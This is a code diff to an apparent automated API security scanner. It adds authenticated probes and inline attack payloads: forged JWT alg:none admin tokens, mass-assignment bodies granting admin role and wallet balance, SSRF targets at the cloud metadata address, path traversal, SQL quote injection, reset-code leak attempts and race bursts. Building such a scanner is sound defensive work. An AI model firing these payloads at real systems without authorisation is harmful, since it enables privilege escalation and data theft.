@@ -116,9 +116,31 @@ export class ApiExecutor implements Executor {
       : Math.min(24, Math.max(2, Math.ceil(cappedRps / 4)));
 
     const isWriteMethod = ['POST', 'PUT', 'PATCH', 'DELETE'].includes(method);
-    const bodyStr = isWriteMethod
-      ? JSON.stringify(tc.params?.sampleBody ?? { email: 'probe@aether.local', password: 'invalid-probe-password' })
-      : undefined;
+    const baseBody: Record<string, unknown> = {
+      ...(tc.params?.sampleBody ?? {}),
+    };
+    if (isWriteMethod && ctx.sampleValues) {
+      for (const field of tc.params?.bodyFields ?? Object.keys(baseBody)) {
+        if (ctx.sampleValues[field] && (baseBody[field] === undefined || baseBody[field] === 'PROBE-1' || baseBody[field] === 'probe')) {
+          baseBody[field] = ctx.sampleValues[field];
+        }
+      }
+    }
+    if (isWriteMethod && Object.keys(baseBody).length === 0) {
+      baseBody.email = ctx.authSession?.email ?? 'probe@aether.local';
+      baseBody.password = 'invalid-probe-password';
+    }
+    const bodyStr = isWriteMethod ? JSON.stringify(baseBody) : undefined;
+    const rateHeaders: Record<string, string> = {};
+    if (isWriteMethod) rateHeaders['Content-Type'] = 'application/json';
+    if (
+      checkRateLimit &&
+      ctx.authSession &&
+      !/login|signin|auth|session|forgot|reset|register/i.test(rawPath)
+    ) {
+      if (ctx.authSession.cookieHeader) rateHeaders.Cookie = ctx.authSession.cookieHeader;
+      if (ctx.authSession.bearerToken) rateHeaders.Authorization = `Bearer ${ctx.authSession.bearerToken}`;
+    }
 
     if (ctx.signal.aborted) {
       throw new KillSwitchTriggeredError();
@@ -136,7 +158,7 @@ export class ApiExecutor implements Executor {
           duration: durationSec,
           overallRate: cappedRps,
           timeout: 10,
-          headers: isWriteMethod ? { 'Content-Type': 'application/json' } : undefined,
+          headers: Object.keys(rateHeaders).length > 0 ? rateHeaders : undefined,
           body: bodyStr,
         },
         (err, res) => {
@@ -298,6 +320,53 @@ export class ApiExecutor implements Executor {
     let firstReqLog: ExecutionResult['requestLog'];
     let firstResLog: ExecutionResult['responseLog'];
 
+    const authHeaders: Record<string, string> = {};
+    if (ctx.authSession?.cookieHeader) authHeaders.Cookie = ctx.authSession.cookieHeader;
+    if (ctx.authSession?.bearerToken) authHeaders.Authorization = `Bearer ${ctx.authSession.bearerToken}`;
+    const hasAuth = Object.keys(authHeaders).length > 0;
+
+    const knownFields = [
+      ...new Set([
+        ...(tc.params?.bodyFields ?? []),
+        ...Object.keys(tc.params?.sampleBody ?? {}),
+      ]),
+    ];
+    const effectiveSampleBody: Record<string, unknown> = { ...(tc.params?.sampleBody ?? {}) };
+    const sessionDomain = ctx.authSession?.email?.includes('@')
+      ? ctx.authSession.email.split('@')[1]
+      : '';
+    const isGenericPlaceholder = (field: string, val: unknown): boolean => {
+      if (val === undefined || val === null || val === '') return true;
+      const s = String(val).trim();
+      if (/^(probe|probe-1|sku-?1|item-?1|product-?1|test|demo)$/i.test(s)) return true;
+      if (/email|recipient/i.test(field)) {
+        if (ctx.authSession?.email && s.toLowerCase() === ctx.authSession.email.toLowerCase()) return false;
+        if (sessionDomain && s.toLowerCase().endsWith(`@${sessionDomain.toLowerCase()}`)) return false;
+        return /probe|example\.com|example\.org|test\.com|alice@|bob@|recipient@|user@|aether\.local/i.test(s);
+      }
+      if (/sku|item|product/i.test(field)) {
+        return /^(probe|sku|item|product|abc|widget)/i.test(s);
+      }
+      if (/code|coupon|promo|voucher/i.test(field)) {
+        return /^(probe|test|demo|discount|promo|coupon|save|code|free)/i.test(s);
+      }
+      return false;
+    };
+
+    for (const f of knownFields) {
+      const hint =
+        ctx.sampleValues?.[f] ??
+        (/sku|item|product/i.test(f) ? ctx.sampleValues?.sku : undefined) ??
+        (/code|coupon|promo|voucher/i.test(f) ? ctx.sampleValues?.code ?? ctx.sampleValues?.coupon : undefined);
+      if (hint && isGenericPlaceholder(f, effectiveSampleBody[f])) {
+        effectiveSampleBody[f] = hint;
+      } else if (/^email$/i.test(f) && ctx.authSession?.email && isGenericPlaceholder(f, effectiveSampleBody[f])) {
+        effectiveSampleBody[f] = ctx.authSession.email;
+      } else if (/toemail|recipient/i.test(f) && sessionDomain && isGenericPlaceholder(f, effectiveSampleBody[f])) {
+        effectiveSampleBody[f] = `admin@${sessionDomain}`;
+      }
+    }
+
     const recordProbe = async (
       label: string,
       targetUrl: string,
@@ -383,10 +452,107 @@ export class ApiExecutor implements Executor {
     }
 
     if (unauth.status !== 405) {
-      // 2. IDOR / object ownership enumeration across sibling IDs
+      let raceBurstRan = false;
+      const runAuthenticatedRaceBurst = async () => {
+        if (raceBurstRan) return;
+        raceBurstRan = true;
+        const raceBody: Record<string, unknown> = { ...effectiveSampleBody };
+        if (raceBody.amount === undefined && knownFields.includes('amount')) raceBody.amount = 1;
+        const raceHeaders: Record<string, string> = {
+          'Content-Type': 'application/json',
+          ...authHeaders,
+        };
+        const burst = await Promise.allSettled(
+          Array.from({ length: 6 }, (_, i) =>
+            ctx.guardedFetch(url1, {
+              method,
+              redirect: 'manual',
+              headers: raceHeaders,
+              body: JSON.stringify({
+                ...raceBody,
+                ...(Object.keys(raceBody).length === 0 ? { itemId: 1, quantity: 1, burst: i } : {}),
+              }),
+            }).then(async (r) => ({ status: r.status, text: await r.text() }))
+          )
+        );
+        const successes = burst.filter(
+          (b) => b.status === 'fulfilled' && b.value.status >= 200 && b.value.status < 300
+        ).length;
+        const serverErrors = burst.filter(
+          (b) => b.status === 'fulfilled' && b.value.status >= 500
+        ).length;
+        const isLimitedSingleUse = /redeem|coupon|flash|claim|voucher|promo/i.test(rawPath);
+        if (serverErrors > 0) {
+          observations.push(`Concurrent burst triggered ${serverErrors} HTTP 5xx errors on ${rawPath}`);
+        } else if (
+          (isLimitedSingleUse && successes >= 2) ||
+          (/checkout|transfer|pay|withdraw/i.test(rawPath) && successes >= 5)
+        ) {
+          observations.push(
+            `Concurrent race-condition window: ${successes}/6 parallel ${method} requests succeeded on ${rawPath} without atomic idempotency/lock guard`
+          );
+        }
+      };
+
+      // Run race burst BEFORE other state-consuming probes on single-use / limited-stock endpoints
+      if (isStateChanging && hasAuth && /redeem|coupon|flash|claim|voucher|promo/i.test(rawPath)) {
+        await runAuthenticatedRaceBurst();
+      }
+
+      // 1b. JWT alg:none unsigned token forgery check on auth-protected / privileged routes
+      if (
+        ctx.authSession?.bearerToken &&
+        ctx.authSession.bearerToken.split('.').length >= 2 &&
+        (unauth.status === 401 || unauth.status === 403) &&
+        (looksProtected || Boolean(tc.params?.requiresAuth))
+      ) {
+        const algNoneHeader = Buffer.from(JSON.stringify({ alg: 'none', typ: 'JWT' })).toString('base64url');
+        const basePayload = ctx.authSession.jwtPayload ?? {};
+        const forgedPayloadObj: Record<string, unknown> = {
+          ...basePayload,
+          ...(typeof basePayload.email === 'string' && basePayload.email.includes('@')
+            ? { email: `admin@${basePayload.email.split('@')[1]}` }
+            : {}),
+          role: 'admin',
+          isAdmin: true,
+        };
+        const algNoneBody = Buffer.from(JSON.stringify(forgedPayloadObj)).toString('base64url');
+        const forgedToken = `${algNoneHeader}.${algNoneBody}.`;
+        const algRes = await recordProbe('jwt_alg_none_forge', url1, {
+          method,
+          redirect: 'manual',
+          headers: {
+            Authorization: `Bearer ${forgedToken}`,
+            ...(isStateChanging ? { 'Content-Type': 'application/json' } : {}),
+          },
+          body: isStateChanging ? JSON.stringify(effectiveSampleBody) : undefined,
+        });
+        if (algRes.status >= 200 && algRes.status < 300) {
+          observations.push(
+            `JWT alg:none unsigned admin token accepted (privilege escalation) on ${method} ${rawPath}`
+          );
+        }
+      }
+
+      const useSessionForProbes =
+        hasAuth && (unauth.status === 401 || unauth.status === 403 || (isStateChanging && unauth.status === 404));
+      const sessionHeaders: Record<string, string> = useSessionForProbes ? authHeaders : {};
+
+      // 2. IDOR / object ownership enumeration across sibling IDs (unauthenticated OR authenticated low-priv session)
       if (isParameterized) {
-        const sibling = await recordProbe('idor_sibling_id', url2, { method: 'GET' });
-        if (sibling.status === 200 && unauth.status === 200 && sibling.body !== unauth.body) {
+        const sibling1 = useSessionForProbes
+          ? await recordProbe('idor_auth_1', url1, { method: 'GET', headers: sessionHeaders })
+          : unauth;
+        const sibling2 = await recordProbe('idor_sibling_id', url2, {
+          method: 'GET',
+          headers: sessionHeaders,
+        });
+        if (
+          sibling1.status === 200 &&
+          sibling2.status === 200 &&
+          sibling2.body !== sibling1.body &&
+          (!useSessionForProbes || /order|receipt|invoice|profile|user|account/i.test(rawPath))
+        ) {
           observations.push(
             `IDOR potential: sibling identifiers on ${rawPath} both returned distinct records without authorization`
           );
@@ -420,7 +586,7 @@ export class ApiExecutor implements Executor {
           url1,
           {
             method,
-            headers: { 'Content-Type': 'application/json' },
+            headers: { 'Content-Type': 'application/json', ...sessionHeaders },
             body: testBody,
           }
         );
@@ -431,28 +597,63 @@ export class ApiExecutor implements Executor {
           const readBackUrl = rawPath.includes('review')
             ? new URL('/reviews', ctx.targetBaseUrl).toString()
             : url1;
-          const verified = await recordProbe('stored_html_verify', readBackUrl, { method: 'GET' });
+          const verified = await recordProbe('stored_html_verify', readBackUrl, {
+            method: 'GET',
+            headers: sessionHeaders,
+          });
           if (verified.body.includes(storedMarker)) {
             observations.push(`Stored unescaped HTML/script markup persisted via ${method} ${rawPath}`);
           }
         }
 
-        const knownFields = [...new Set([
-          ...(tc.params?.bodyFields ?? []),
-          ...Object.keys(tc.params?.sampleBody ?? {}),
-        ])];
-
-        const numericFields = knownFields.filter((f) =>
-          /^(amount|price|total|shippingFee|discount|quantity|qty|balance|delta|bonusCredit|credit)$/i.test(f)
-        );
-        if (numericFields.length > 0) {
-          const tamperBody: Record<string, unknown> = { ...(tc.params?.sampleBody ?? {}) };
-          for (const nf of numericFields.slice(0, 2)) tamperBody[nf] = -100;
-          const negRes = await recordProbe('business_logic_negative_tamper', url1, {
+        // Password-reset / OTP verification code leak probe
+        if (/forgot|reset|otp|recover|verify/i.test(rawPath)) {
+          const resetEmail = ctx.authSession?.email
+            ? `admin@${sessionDomain}`
+            : String(effectiveSampleBody.email ?? 'admin@probe.local');
+          const resetRes = await recordProbe('auth_reset_code_leak_probe', url1, {
             method,
             headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ ...effectiveSampleBody, email: resetEmail }),
+          });
+          if (
+            resetRes.status >= 200 &&
+            resetRes.status < 300 &&
+            /"(?:debugResetCode|resetCode|resetToken|verificationCode|otp|tempCode)"\s*:\s*"?[A-Za-z0-9_-]{3,}"?/i.test(
+              resetRes.body
+            )
+          ) {
+            observations.push(
+              `Password reset code or verification token leaked directly in HTTP ${resetRes.status} JSON response on ${method} ${rawPath}`
+            );
+          }
+        }
+
+        const numericFields = knownFields.filter((f) =>
+          /^(amount|price|total|shippingFee|discount|discountPercent|quantity|qty|balance|delta|bonusCredit|credit)$/i.test(
+            f
+          )
+        );
+        if (numericFields.length > 0) {
+          const tamperBody: Record<string, unknown> = { ...effectiveSampleBody };
+          for (const nf of numericFields.slice(0, 2)) tamperBody[nf] = -100;
+          let negRes = await recordProbe('business_logic_negative_tamper', url1, {
+            method,
+            headers: { 'Content-Type': 'application/json', ...sessionHeaders },
             body: JSON.stringify(tamperBody),
           });
+          if ((negRes.status === 404 || negRes.status === 400) && ctx.authSession?.email) {
+            const recipientKeys = knownFields.filter((f) => /toemail|recipient|targetemail/i.test(f));
+            if (recipientKeys.length > 0) {
+              const fallbackBody = { ...tamperBody };
+              for (const rk of recipientKeys) fallbackBody[rk] = ctx.authSession.email;
+              negRes = await recordProbe('business_logic_negative_tamper_fallback', url1, {
+                method,
+                headers: { 'Content-Type': 'application/json', ...sessionHeaders },
+                body: JSON.stringify(fallbackBody),
+              });
+            }
+          }
           if (negRes.status >= 200 && negRes.status < 300) {
             observations.push(
               `Business logic accepted negative/tampered values on [${numericFields.slice(0, 2).join(', ')}] at ${method} ${rawPath} (HTTP ${negRes.status})`
@@ -462,14 +663,15 @@ export class ApiExecutor implements Executor {
 
         if (knownFields.length > 0 || /user|profile|account|session|register|order|checkout|admin/i.test(rawPath)) {
           const massBody: Record<string, unknown> = {
-            ...(tc.params?.sampleBody ?? {}),
+            ...effectiveSampleBody,
+            ...(ctx.authSession?.email && !effectiveSampleBody.email ? { email: ctx.authSession.email } : {}),
             role: 'admin',
             isAdmin: true,
             walletBalance: 99999,
           };
           const massRes = await recordProbe('mass_assignment_probe', url1, {
             method,
-            headers: { 'Content-Type': 'application/json' },
+            headers: { 'Content-Type': 'application/json', ...sessionHeaders },
             body: JSON.stringify(massBody),
           });
           if (
@@ -485,19 +687,27 @@ export class ApiExecutor implements Executor {
 
         const urlField = knownFields.find((f) => /(url|uri|webhook|callback|carrier|endpoint|avatar|fetch)/i.test(f));
         if (urlField) {
-          const ssrfBody: Record<string, unknown> = {
-            ...(tc.params?.sampleBody ?? {}),
-            [urlField]: 'http://169.254.169.254/latest/meta-data/',
-          };
-          const ssrfRes = await recordProbe('ssrf_loopback_probe', url1, {
-            method,
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify(ssrfBody),
-          });
-          if (ssrfRes.status >= 200 && ssrfRes.status < 300) {
-            observations.push(
-              `URL/webhook feature accepted unvalidated internal metadata target via "${urlField}" on ${method} ${rawPath} (HTTP ${ssrfRes.status})`
-            );
+          const ssrfCandidates = [
+            'http://169.254.169.254/latest/meta-data/',
+            new URL('/api/health', ctx.targetBaseUrl).toString(),
+            new URL('/', ctx.targetBaseUrl).toString(),
+          ];
+          for (const ssrfTarget of ssrfCandidates) {
+            const ssrfBody: Record<string, unknown> = {
+              ...effectiveSampleBody,
+              [urlField]: ssrfTarget,
+            };
+            const ssrfRes = await recordProbe('ssrf_loopback_probe', url1, {
+              method,
+              headers: { 'Content-Type': 'application/json', ...sessionHeaders },
+              body: JSON.stringify(ssrfBody),
+            });
+            if (ssrfRes.status >= 200 && ssrfRes.status < 300 && !/"error"\s*:/i.test(ssrfRes.body)) {
+              observations.push(
+                `SSRF internal loopback/metadata target fetched cleanly via "${urlField}=${ssrfTarget}" on ${method} ${rawPath} (HTTP ${ssrfRes.status})`
+              );
+              break;
+            }
           }
         }
       } else {
@@ -505,6 +715,7 @@ export class ApiExecutor implements Executor {
         reflectUrl.searchParams.set(qParam, markupCanary);
         const reflected = await recordProbe('canary_query_reflection', reflectUrl.toString(), {
           method: 'GET',
+          headers: sessionHeaders,
           redirect: 'manual',
         });
         const contentType = (reflected.headers['content-type'] ?? '').toLowerCase();
@@ -519,7 +730,10 @@ export class ApiExecutor implements Executor {
           for (const candidate of ['../seed.mjs', '../server.mjs', 'state.json']) {
             const travUrl = new URL(url1);
             travUrl.searchParams.set(qParam, candidate);
-            const trav = await recordProbe('path_traversal_probe', travUrl.toString(), { method: 'GET' });
+            const trav = await recordProbe('path_traversal_probe', travUrl.toString(), {
+              method: 'GET',
+              headers: sessionHeaders,
+            });
             if (
               trav.status === 200 &&
               /(?:export function|createAppServer|"apiToken"|"password")/.test(trav.body)
@@ -547,31 +761,43 @@ export class ApiExecutor implements Executor {
         }
 
         if (/webhook|preview|proxy|fetch|carrier/i.test(`${qParam} ${rawPath}`)) {
-          const getSsrfUrl = new URL(url1);
           const urlKey = /(url|uri|webhook|callback|carrier|target)/i.test(qParam) ? qParam : 'url';
-          getSsrfUrl.searchParams.set(urlKey, 'http://169.254.169.254/latest/meta-data/');
-          const getSsrf = await recordProbe('ssrf_loopback_query_probe', getSsrfUrl.toString(), {
-            method: 'GET',
-            redirect: 'manual',
-          });
-          if (getSsrf.status >= 200 && getSsrf.status < 300) {
-            observations.push(
-              `GET URL/webhook endpoint accepted internal metadata URL (${urlKey}=169.254.169.254) without SSRF guard on ${rawPath}`
-            );
+          const getSsrfTargets = [
+            'http://169.254.169.254/latest/meta-data/',
+            new URL('/api/health', ctx.targetBaseUrl).toString(),
+            new URL('/', ctx.targetBaseUrl).toString(),
+          ];
+          for (const targetUrl of getSsrfTargets) {
+            const getSsrfUrl = new URL(url1);
+            getSsrfUrl.searchParams.set(urlKey, targetUrl);
+            const getSsrf = await recordProbe('ssrf_loopback_query_probe', getSsrfUrl.toString(), {
+              method: 'GET',
+              headers: sessionHeaders,
+              redirect: 'manual',
+            });
+            if (getSsrf.status >= 200 && getSsrf.status < 300 && !/"error"\s*:/i.test(getSsrf.body)) {
+              observations.push(
+                `SSRF internal loopback/metadata URL accepted via GET (${urlKey}=${targetUrl}) on ${rawPath} (HTTP ${getSsrf.status})`
+              );
+              break;
+            }
           }
         }
 
         if (/export|report|order|query|filter/i.test(rawPath)) {
           const faultUrl = new URL(url1);
           faultUrl.searchParams.set('id', "1'");
-          const fault = await recordProbe('query_fault_probe', faultUrl.toString(), { method: 'GET' });
+          const fault = await recordProbe('query_fault_probe', faultUrl.toString(), {
+            method: 'GET',
+            headers: sessionHeaders,
+          });
           if (fault.status >= 500 || /"stack"\s*:|syntax error/i.test(fault.body)) {
             observations.push(`Unhandled server HTTP ${fault.status} and stack trace leaked on ${rawPath}`);
           }
         }
       }
 
-      // 4. Cross-origin CSRF header verification & 5. Concurrency/race probe on state-changing routes
+      // 4. Cross-origin CSRF header verification & 5. Authenticated Concurrency/race probe on state-changing routes
       if (isStateChanging) {
         const csrfProbe = await recordProbe('csrf_cross_origin', url1, {
           method,
@@ -579,7 +805,7 @@ export class ApiExecutor implements Executor {
             'Content-Type': 'application/json',
             Origin: 'http://untrusted-site.invalid',
           },
-          body: JSON.stringify(tc.params?.sampleBody ?? { itemId: 1, quantity: 1 }),
+          body: JSON.stringify(effectiveSampleBody),
         });
         if (csrfProbe.status >= 200 && csrfProbe.status < 300) {
           observations.push(
@@ -587,29 +813,7 @@ export class ApiExecutor implements Executor {
           );
         }
 
-        const burst = await Promise.allSettled(
-          Array.from({ length: 4 }, (_, i) =>
-            ctx.guardedFetch(url1, {
-              method,
-              redirect: 'manual',
-              headers: { 'Content-Type': 'application/json' },
-              body: JSON.stringify(tc.params?.sampleBody ?? { itemId: 1, quantity: 1, burst: i }),
-            }).then(async (r) => ({ status: r.status, text: await r.text() }))
-          )
-        );
-        const successes = burst.filter(
-          (b) => b.status === 'fulfilled' && b.value.status >= 200 && b.value.status < 300
-        ).length;
-        const serverErrors = burst.filter(
-          (b) => b.status === 'fulfilled' && b.value.status >= 500
-        ).length;
-        if (serverErrors > 0) {
-          observations.push(`Concurrent burst triggered ${serverErrors} HTTP 5xx errors on ${rawPath}`);
-        } else if (/checkout|transfer|redeem|coupon|pay|claim|flash|withdraw/i.test(rawPath) && successes >= 4) {
-          observations.push(
-            `Concurrent race-condition window: ${successes}/4 parallel ${method} requests succeeded on ${rawPath} without idempotency/lock guard`
-          );
-        }
+        await runAuthenticatedRaceBurst();
       }
     }
 
